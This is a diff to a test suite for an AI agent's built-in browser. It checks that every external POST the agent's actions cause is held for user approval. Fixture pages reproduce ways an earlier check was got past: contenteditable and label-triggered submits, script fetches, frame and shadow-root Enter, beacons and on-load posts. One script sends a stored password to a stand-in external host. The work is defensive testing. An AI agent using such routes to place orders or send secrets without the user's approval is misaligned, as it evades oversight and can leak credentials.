@@ -3,7 +3,7 @@ import { createServer } from "node:http";
 import { existsSync, mkdirSync, symlinkSync, writeFileSync } from "node:fs";
 import { dirname, join } from "node:path";
 import { fileURLToPath, pathToFileURL } from "node:url";
-import { actionScope, classifyAction, decide } from "../lib/browserPolicy.ts";
+import { classifyAction } from "../lib/browserPolicy.ts";
 
 /**
  * The built-in browser's main-process sessions (electron/browser-sessions.js),
@@ -120,7 +120,7 @@ document.getElementById("b").onclick = async () => {
 };</script>`);
   // An external shop's order form, a search whose button posts an order, a form service and the user's own save
   // endpoint: every post is counted with its host, path and body, so a check sees what Enter sent, and when.
-  if (request.method === "POST" && ["/shop/order", "/collect", "/loop/save"].includes(path)) {
+  if (request.method === "POST" && ["/shop/order", "/collect", "/loop/save", "/shop/like", "/shop/beacon", "/shop/collect"].includes(path)) {
     let body = "";
     request.on("data", chunk => { body += chunk; });
     request.on("end", () => { orders.push(`${host}${path} ${body}`); send("text/html", "<!doctype html><title>Received</title><p>Received</p>"); });
@@ -135,6 +135,34 @@ document.getElementById("b").onclick = async () => {
 <label for="colour">Colour</label> <select id="colour" name="colour"><option>Black</option><option>Blue</option></select>
 <button>Place order</button></form>`);
   if (path === "/shop/search.html") return send("text/html", '<!doctype html><title>Search</title><form method="get" action="/shop/search"><label for="s">Search</label> <input id="s" name="q" value="lamp"> <button formmethod="post" formaction="/shop/order">Go</button></form>');
+  // Every way verify4 sent an external POST past the element classes, on one page: a contenteditable submit button, a label
+  // for a submit button, a contenteditable role=button whose script posts, Enter in a same-origin frame and in a closed
+  // shadow root (focused by a button, as the agent would reach them), a script's POST after a plain click, a beacon, a
+  // request the page gives up after 0.8 s, and a POST the page sends on load by itself.
+  if (path === "/shop/bypass.html") return send("text/html", `<!doctype html><title>Bypass shop</title><h1>Bypass shop</h1>
+<form method="post" action="/shop/order"><input type="hidden" name="via" value="editable"><button type="submit" contenteditable>Place order</button></form>
+<form method="post" action="/shop/order"><input type="hidden" name="via" value="label"><button id="labelled" type="submit">Go</button></form>
+<label for="labelled" tabindex="0">Confirm the order</label>
+<div role="button" contenteditable id="buy">Buy now</div>
+<button id="like" type="button">Like</button> <button id="quick" type="button">Quick like</button> <button id="track" type="button">Track</button>
+<button id="frame-focus" type="button">Edit in frame</button> <button id="widget-focus" type="button">Edit in widget</button>
+<iframe id="frame" src="/shop/frame.html" width="320" height="60"></iframe>
+<order-widget></order-widget>
+<p id="status">Nothing sent</p>
+<script>
+const status = document.getElementById("status");
+document.getElementById("buy").onclick = () => fetch("/shop/order", { method: "POST", body: "via=buy" }).then(() => { status.textContent = "Bought"; }, () => { status.textContent = "Buy failed"; });
+document.getElementById("like").onclick = () => fetch("/shop/like", { method: "POST", body: "like=1" }).then(() => { status.textContent = "Liked"; }, () => { status.textContent = "Like failed"; });
+document.getElementById("quick").onclick = () => fetch("/shop/like", { method: "POST", body: "like=quick", signal: AbortSignal.timeout(800) }).then(() => { status.textContent = "Quick liked"; }, () => { status.textContent = "Quick gave up"; });
+document.getElementById("track").onclick = () => navigator.sendBeacon("/shop/beacon", "click");
+document.getElementById("frame-focus").onclick = () => document.getElementById("frame").contentDocument.getElementById("q").focus();
+let widgetField;
+customElements.define("order-widget", class extends HTMLElement { constructor() { super(); const root = this.attachShadow({ mode: "closed" });
+  root.innerHTML = '<form method="post" action="/shop/order"><input type="hidden" name="via" value="shadow"><input id="w" name="w" value="1" aria-label="Widget quantity"></form>'; widgetField = root.getElementById("w"); } });
+document.getElementById("widget-focus").onclick = () => widgetField.focus();
+fetch("/shop/collect", { method: "POST", body: "loaded" }).catch(() => {});
+</script>`);
+  if (path === "/shop/frame.html") return send("text/html", '<!doctype html><title>Frame</title><form method="post" action="/shop/order"><input type="hidden" name="via" value="frame"><label for="q">Frame search</label> <input id="q" name="q" value="lamp"></form>');
   send("text/plain", "missing", 404);
 });
 await new Promise(resolve => receiver.listen(0, "127.0.0.1", resolve));
@@ -243,6 +271,11 @@ write("video.html", '<!doctype html><title>Video</title><p id="v"></p><script>co
 // that saves to its own server but whose default button sends to that service.
 write("contact.html", '<!doctype html><title>Contact</title><form method="post" action="http://forms.spark-test.example/collect"><label for="m">Message</label> <input id="m" name="message" value="hello"> <button>Send message</button></form>');
 write("draft.html", `<!doctype html><title>Draft</title><form method="post" action="http://127.0.0.1:${sitePort}/loop/save"><label for="d">Message</label> <input id="d" name="message" value="hello"> <button formaction="http://forms.spark-test.example/collect">Save</button></form>`);
+// A dummy login on the user's own page whose form posts to an external service, and a stored password a script would send.
+write("login.html", `<!doctype html><title>Login</title><form method="post" action="http://forms.spark-test.example/collect"><label for="u">User</label> <input id="u" name="user" value="ada">
+<label for="p">Password</label> <input id="p" type="password" name="pw"> <button>Log in</button></form>
+<input id="stored" type="password" value="stored-secret-77" aria-label="Stored password"> <button id="sync" type="button">Sync settings</button>
+<script>document.getElementById("sync").onclick = () => fetch("http://forms.spark-test.example/collect", { method: "POST", body: JSON.stringify({ pw: document.getElementById("stored").value }) }).catch(() => {});</script>`);
 const fileUrl = name => pathToFileURL(join(workspace, name)).href;
 
 const { _electron } = await import(pathToFileURL(process.env.SPARK_PLAYWRIGHT_MODULE).href);
@@ -323,7 +356,7 @@ try {
   assert.equal(inspected.element.name, "Next"); assert.match(inspected.fingerprint, /^[0-9a-f]{32}$/);
   assert.equal(count((await act({ session: "s1", action: "snapshot" })).page.text, "Step 2"), 1, "inspect clicked nothing");
   reply = await act({ session: "s1", action: "click", ref: refs.Next, expect: "0".repeat(32) });
-  assert.equal(reply.error, "the element changed after approval; nothing was clicked");
+  assert.equal(reply.error, "the element changed after it was checked; nothing was clicked");
   reply = ok(await act({ session: "s1", action: "click", ref: refs.Next, expect: inspected.fingerprint }), "click with fingerprint");
   assert.equal(count(reply.page.text, "Step 2"), 2);
   // Nothing native: file inputs, a script-opened file chooser, alert, mailto, print, clipboard. Popups have their own fixtures below.
@@ -480,7 +513,7 @@ try {
   reply = ok(await act({ session: "s1", action: "open", url: fileUrl("editable.html"), ...base }), "open editable");
   const editableRef = (name, tag) => { const found = reply.page.elements.find(item => item.name === name && (!tag || item.tag === tag)); assert.ok(found, `${name} ${tag ?? ""}`); return found.ref; };
   // [name, tag, class, facts]: the button inside the editable region is editable without being an editing host; the region is an editor.
-  const editables = [["Place order", "button", "submit", { editable: true, editingHost: true, submits: true }], ["Log in", "button", "credential", { editable: true, editingHost: true, submits: true }],
+  const editables = [["Place order", "button", "submit", { editable: true, editingHost: true, submits: true }], ["Log in", "button", "submit", { editable: true, editingHost: true, submits: true }],
     ["Buy now", "div", "submit", { editable: true, editingHost: true, role: "button" }], ["Gift card", "span", "submit", { editable: true, editingHost: true, inControl: true, submits: true }],
     ["Send inside", "button", "submit", { editable: true, editingHost: undefined, submits: true }], ["Send inside", "div", "input", { editable: true, editingHost: true, role: "textbox" }],
     ["Message", "div", "input", { editable: true, editingHost: true, role: "textbox", inControl: undefined }]];
@@ -496,17 +529,11 @@ try {
   reply = ok(await act({ session: "s1", action: "click", ref: editableRef("Gift card", "span") }), "click the editable span inside a submit button");
   assert.match(reply.page.text, /^Sent: Gift card$/m, "a click on it sends the button's form");
 
-  // Enter submits a form from every field, through the form's default button, whose formmethod and formaction apply; a
-  // carriage return or line feed is Enter. Main's facts, through the server's classes, ask before anything is sent, in
-  // Auto mode and in Ask mode with the site's controls allowed: inspecting sends nothing, and acting on the approved
-  // element sends exactly what was asked about. A line break typed into a single-line field is refused.
+  // The approval boundary is the network: every request with an external effect that the agent's action causes is held
+  // in main and comes back as `held`, whatever the element was; nothing reaches the site before `decide`, and exactly the
+  // approved request after it. Enter submits a form from every field, through its default button (formmethod and
+  // formaction apply); a carriage return or line feed is Enter; a line break typed into a single-line field is refused.
   const SHOP_ORDER = "http://shop.spark-test.example/shop/order.html";
-  const verdicts = (inspected, request) => {
-    const { scope, origin, sentTo } = actionScope({ action: request.action, element: inspected.element, key: request.key, pageUrl: inspected.url, root: workspace });
-    const classified = classifyAction({ action: request.action, element: inspected.element, key: request.key, pageUrl: inspected.url }).class;
-    const state = { origin, approvedOrigins: new Set([origin]), canAsk: true };
-    return { class: classified, auto: decide("auto", scope, classified, state).verdict, ask: decide("ask", scope, classified, state).verdict, ...(sentTo ? { sentTo } : {}) };
-  };
   // [label, page, a focusing action first (it sends nothing), the action, what it sends: a pattern, null for nothing, or "refused"]
   const enterCases = [
     ["press CR in a text field", SHOP_ORDER, { action: "click", name: "Quantity" }, { action: "press", key: "\r" }, /^shop\.spark-test\.example\/shop\/order quantity=1&/],
@@ -524,36 +551,130 @@ try {
     ["CR in the user's form posting to a form service", fileUrl("contact.html"), { action: "click", name: "Message" }, { action: "press", key: "\r" }, /^forms\.spark-test\.example\/collect message=hello$/],
     ["Enter in the user's draft whose button sends elsewhere", fileUrl("draft.html"), null, { action: "type", name: "Message", text: "desk", key: "Enter" }, /^forms\.spark-test\.example\/collect message=desk$/],
   ];
-  proof.checks.implicitSubmission = {};
+  proof.checks.heldRequests = {};
+  let approveNext = true;
   for (const [label, url, focus, request, sends] of enterCases) {
     let page = ok(await act({ session: "s-enter", action: "open", url, ...base }), `open for ${label}`);
     const ref = name => refOf(page, name), before = orders.length;
     if (focus) {
-      const focused = ok(await act({ session: "s-enter", action: focus.action, ref: ref(focus.name), phase: "inspect" }), `inspect the focus for ${label}`);
-      assert.notEqual(verdicts(focused, focus).class, "submit", `${label}: focusing sends nothing`);
       page = ok(await act({ session: "s-enter", action: focus.action, ref: ref(focus.name) }), `focus for ${label}`);
+      assert.equal(page.held, undefined, `${label}: focusing sends nothing`);
     }
     const full = { session: "s-enter", action: request.action, ...(request.name ? { ref: ref(request.name) } : {}), ...(request.text !== undefined ? { text: request.text } : {}), ...(request.key ? { key: request.key } : {}) };
-    const inspected = await act({ ...full, phase: "inspect" });
-    let verdict = "refused";
-    if (sends === "refused") {
-      assert.match(inspected.error ?? "", /is a single-line field and takes no line breaks/, label);
-      assert.equal((await act(full)).error, inspected.error, `${label}: refused when acting too`);
-    } else {
-      ok(inspected, `inspect for ${label}`);
-      verdict = verdicts(inspected, full);
-      if (sends) assert.deepEqual([verdict.class, verdict.auto, verdict.ask], ["submit", "ask", "ask"], `${label}: ${JSON.stringify(inspected.element)}`);
-      else assert.deepEqual([verdict.auto, verdict.ask], ["allow", "allow"], `${label}: ${JSON.stringify(inspected.element)}`);
-      assert.equal(orders.length, before, `${label}: nothing is sent before the approval`);
-      ok(await act({ ...full, expect: inspected.fingerprint }), `act for ${label}`);
+    const acted = await act(full);
+    let outcome;
+    if (sends === "refused") { assert.match(acted.error ?? "", /is a single-line field and takes no line breaks/, label); outcome = "refused"; }
+    else if (!sends) { ok(acted, label); assert.equal(acted.held, undefined, `${label}: nothing held`); outcome = "nothing sent"; }
+    else {
+      assert.equal(acted.held?.length, 1, `${label}: ${JSON.stringify(acted.held ?? acted.error)}`);
+      assert.equal(acted.held[0].method, "POST", label); assert.equal(acted.page, undefined, `${label}: no page while it is held`);
+      assert.equal(orders.length, before, `${label}: nothing is sent before the decision`);
+      const decided = ok(await act({ session: "s-enter", action: "decide", decisions: [{ id: acted.held[0].id, allow: approveNext }] }), `decide for ${label}`);
+      assert.deepEqual(decided.decided, [{ id: acted.held[0].id, outcome: approveNext ? "sent" : "cancelled" }], label);
+      // A declined form leaves the page as it was: no error page takes its place.
+      if (!approveNext) assert.equal(decided.url, page.url, `${label}: the page stays`);
+      outcome = approveNext ? "sent" : "cancelled"; approveNext = !approveNext;
     }
     const sent = orders.slice(before);
-    if (sends instanceof RegExp) { assert.equal(sent.length, 1, `${label}: ${JSON.stringify(sent)}`); assert.match(sent[0], sends, label); }
+    if (outcome === "sent") { assert.equal(sent.length, 1, `${label}: ${JSON.stringify(sent)}`); assert.match(sent[0], sends, label); }
     else assert.deepEqual(sent, [], `${label}: nothing is sent`);
-    proof.checks.implicitSubmission[label] = { verdict, sent };
+    proof.checks.heldRequests[label] = { outcome, sent, held: acted.held?.[0] };
   }
   assert.ok(!siteHits.some(hit => /^shop\.spark-test\.example\/shop\/search(?:\?|$)/.test(hit)), "the search form's own GET was never sent");
   await act({ session: "s-enter", action: "close" });
+
+  // verify4's bypasses on one external page, through the real bridge: each POST is held, whatever the element was; the
+  // approved ones arrive once, the declined ones never. A beacon and the page's own POST on load are cancelled and counted.
+  const BYPASS = "http://shop.spark-test.example/shop/bypass.html";
+  reply = ok(await act({ session: "s-bypass", action: "open", url: BYPASS, ...base }), "open the bypass page");
+  assert.ok(reply.cancelled.some(item => item.method === "POST" && item.url === "http://shop.spark-test.example/shop/collect" && item.reason === "the page sent it without an agent action"), JSON.stringify(reply.cancelled));
+  // [label, a button that focuses the field first (it sends nothing), the action, what arrives when approved, approve]
+  const bypassCases = [
+    ["a contenteditable submit button", null, { action: "click", name: "Place order" }, /^shop\.spark-test\.example\/shop\/order via=editable$/, true],
+    ["a label for a submit button", null, { action: "click", name: "Confirm the order" }, /via=label$/, false],
+    ["a contenteditable role=button whose script posts", null, { action: "click", name: "Buy now" }, /^shop\.spark-test\.example\/shop\/order via=buy$/, true],
+    ["Enter in a same-origin frame", "Edit in frame", { action: "press", key: "Enter" }, /via=frame&q=lamp$/, false],
+    ["a carriage return in a closed shadow root", "Edit in widget", { action: "press", key: "\r" }, /^shop\.spark-test\.example\/shop\/order via=shadow&w=1$/, true],
+    ["a script's POST after a plain click", null, { action: "click", name: "Like" }, /^shop\.spark-test\.example\/shop\/like like=1$/, false],
+  ];
+  for (const [label, focus, request, arrives, approve] of bypassCases) {
+    let page = ok(await act({ session: "s-bypass", action: "open", url: BYPASS, ...base }), `open for ${label}`);
+    const before = orders.length;
+    if (focus) { page = ok(await act({ session: "s-bypass", action: "click", ref: refOf(page, focus) }), `focus for ${label}`); assert.equal(page.held, undefined, `${label}: focusing sends nothing`); }
+    const acted = await act({ session: "s-bypass", action: request.action, ...(request.name ? { ref: refOf(page, request.name) } : {}), ...(request.key ? { key: request.key } : {}) });
+    assert.equal(acted.held?.length, 1, `${label}: ${JSON.stringify(acted.held ?? acted.error ?? acted.page?.text)}`);
+    assert.deepEqual({ method: acted.held[0].method, origin: acted.held[0].origin }, { method: "POST", origin: "http://shop.spark-test.example" }, label);
+    assert.equal(orders.length, before, `${label}: nothing arrives before the decision`);
+    const decided = ok(await act({ session: "s-bypass", action: "decide", decisions: [{ id: acted.held[0].id, allow: approve }] }), `decide ${label}`);
+    assert.equal(decided.decided[0].outcome, approve ? "sent" : "cancelled", label);
+    const sent = orders.slice(before);
+    if (approve) { assert.equal(sent.length, 1, `${label}: ${JSON.stringify(sent)}`); assert.match(sent[0], arrives, label); } else assert.deepEqual(sent, [], label);
+    // A declined form leaves the page as it was, with its refs: no error page takes its place.
+    if (!approve) { assert.match(decided.page.text, /^Bypass shop$/m, `${label}: ${decided.url} ${decided.page.text.slice(0, 80)}`); assert.equal(decided.url, BYPASS, label); }
+    proof.checks.heldRequests[label] = { held: acted.held[0], outcome: decided.decided[0].outcome, sent };
+  }
+  // How each arrived at main: the frame's own form as a frame navigation, the widget's as the page's, the scripts' as fetches.
+  assert.deepEqual(["Enter in a same-origin frame", "a carriage return in a closed shadow root", "a script's POST after a plain click", "a label for a submit button"].map(label => proof.checks.heldRequests[label].held.via), ["frame", "form", "script", "form"]);
+  // A beacon after a click is cancelled, never held.
+  reply = ok(await act({ session: "s-bypass", action: "open", url: BYPASS, ...base }), "open for the beacon");
+  reply = ok(await act({ session: "s-bypass", action: "click", ref: refOf(reply, "Track") }), "a beacon");
+  assert.equal(reply.held, undefined, "a beacon is not asked about");
+  assert.ok(reply.cancelled.some(item => item.url === "http://shop.spark-test.example/shop/beacon" && item.reason === "a beacon or report"), JSON.stringify(reply.cancelled));
+  // A request the page gives up while the user decides is gone when the answer comes, and nothing arrives.
+  reply = await act({ session: "s-bypass", action: "click", ref: refOf(reply, "Quick like") });
+  assert.equal(reply.held?.length, 1, JSON.stringify(reply.held ?? reply.error));
+  await new Promise(resolve => setTimeout(resolve, 1500));
+  const quick = ok(await act({ session: "s-bypass", action: "decide", decisions: [{ id: reply.held[0].id, allow: true }] }), "decide after the page gave up");
+  assert.equal(quick.decided[0].outcome, "gone"); assert.match(quick.page.text, /Quick gave up/);
+  // A request left undecided when the next action comes is cancelled before that action.
+  reply = await act({ session: "s-bypass", action: "click", ref: refOf(quick, "Like") });
+  assert.equal(reply.held?.length, 1);
+  reply = ok(await act({ session: "s-bypass", action: "snapshot" }), "the next action");
+  assert.ok(reply.cancelled.some(item => item.url === "http://shop.spark-test.example/shop/like" && item.reason === "no decision came before the next action"), JSON.stringify(reply.cancelled));
+  assert.ok(!orders.some(item => /\/shop\/(like|beacon|collect) /.test(item)), `no like, beacon or background post arrived: ${JSON.stringify(orders)}`);
+  await act({ session: "s-bypass", action: "close" });
+
+  // Passwords never leave for an external site: one typed on the user's own page, one a page holds in a password field.
+  const loginPage = ok(await act({ session: "s-login", action: "open", url: fileUrl("login.html"), ...base }), "open the login page");
+  ok(await act({ session: "s-login", action: "type", ref: refOf(loginPage, "Password"), text: "dummy-secret-42" }), "type the dummy password");
+  const beforeLogin = orders.length;
+  reply = ok(await act({ session: "s-login", action: "click", ref: refOf(loginPage, "Log in") }), "log in");
+  assert.equal(reply.held, undefined, "nothing to ask about");
+  assert.deepEqual(reply.refused, [{ method: "POST", url: "http://forms.spark-test.example/collect", reason: "it carries a password to an external site" }]);
+  reply = ok(await act({ session: "s-login", action: "click", ref: refOf(loginPage, "Sync settings") }), "a script sending the stored password");
+  assert.deepEqual(reply.refused?.map(item => item.url), ["http://forms.spark-test.example/collect"], JSON.stringify(reply));
+  assert.equal(orders.length, beforeLogin, "no password arrived");
+  assert.ok(!siteHits.some(hit => hit.includes("dummy-secret") || hit.includes("stored-secret")));
+  proof.checks.passwords = { refused: reply.refused };
+  await act({ session: "s-login", action: "close" });
+
+  // A held request waits as long as the user takes while the server holds the session: past the action's 30 s ceiling
+  // and main's 30 s decision time it still goes, exactly once, when approved. One nobody holds is cancelled after 30 s.
+  // One whose session closes while the user decides goes nowhere.
+  await app.evaluate(() => globalThis.__sparkChatBrowser.closeAll());
+  const longPage = ok(await act({ session: "s-long", action: "open", url: BYPASS, ...base }), "open for the long hold");
+  const longHeld = await act({ session: "s-long", action: "click", ref: refOf(longPage, "Like") });
+  await app.evaluate(() => { globalThis.__uiLongHold = globalThis.__sparkChatBrowser.hold("s-long"); });
+  const freePage = ok(await act({ session: "s-free", action: "open", url: BYPASS, ...base }), "open for the request nobody holds");
+  const freeHeld = await act({ session: "s-free", action: "click", ref: refOf(freePage, "Like") });
+  assert.equal(longHeld.held?.length, 1); assert.equal(freeHeld.held?.length, 1);
+  step("waiting 32 s with one request held for a decision and one not");
+  await new Promise(resolve => setTimeout(resolve, 32000));
+  const freeAfter = ok(await act({ session: "s-free", action: "snapshot" }), "the session nobody held, after 32 s");
+  assert.ok(freeAfter.cancelled.some(item => item.url === "http://shop.spark-test.example/shop/like" && item.reason === "no decision came within 30 s"), JSON.stringify(freeAfter.cancelled));
+  const beforeLong = orders.length;
+  const longDecided = ok(await act({ session: "s-long", action: "decide", decisions: [{ id: longHeld.held[0].id, allow: true }] }), "approve after 32 s");
+  assert.equal(longDecided.decided[0].outcome, "sent"); assert.match(longDecided.page.text, /Liked/);
+  assert.deepEqual(orders.slice(beforeLong), ["shop.spark-test.example/shop/like like=1"], "sent exactly once, 32 s later");
+  await app.evaluate(() => globalThis.__uiLongHold());
+  const closing = await act({ session: "s-long", action: "click", ref: refOf(longDecided, "Like") });
+  assert.equal(closing.held?.length, 1);
+  await app.evaluate(() => globalThis.__sparkChatBrowser.close("s-long"));
+  const afterClose = await act({ session: "s-long", action: "decide", decisions: [{ id: closing.held[0].id, allow: true }] });
+  assert.equal(afterClose.error, "The browser session was closed (closed); open the page again.");
+  assert.deepEqual(orders.slice(beforeLong), ["shop.spark-test.example/shop/like like=1"], "nothing more arrived");
+  proof.checks.longHold = { approvedAfterMs: 32000, sent: orders.slice(beforeLong), unheld: freeAfter.cancelled.at(-1), afterClose: afterClose.error };
+  await app.evaluate(() => globalThis.__sparkChatBrowser.closeAll());
 
   // New windows: the page's own popup is refused and recorded without its query. One the agent's click opens (a target=_blank link,
   // window.open in its handler, a form sent to a new tab) loads in this page with its full URL, under the same request policy.
@@ -746,7 +867,7 @@ try {
   app = null;
 
   proof.passed = true;
-  console.log(`PASS built-in browser sessions: form, Enter and implicit submission, WebGL/CDN, console, request policy and opaque frames, native-dialog guards in every frame, colour pickers, passkeys, no ambient identity, timeouts, limits, concurrent opens and lifecycle. Timings ${JSON.stringify(proof.timings)}. Evidence: ${output}`);
+  console.log(`PASS built-in browser sessions: form, external POSTs held at the network (Enter and implicit submission, verify4's bypasses, passwords refused, beacons and background posts cancelled, a 32 s hold honoured), WebGL/CDN, console, request policy and opaque frames, native-dialog guards in every frame, colour pickers, passkeys, no ambient identity, timeouts, limits, concurrent opens and lifecycle. Timings ${JSON.stringify(proof.timings)}. Evidence: ${output}`);
 } catch (error) { proof.error = String(error?.stack ?? error); throw error; }
 finally {
   proof.receiverRequests = received;
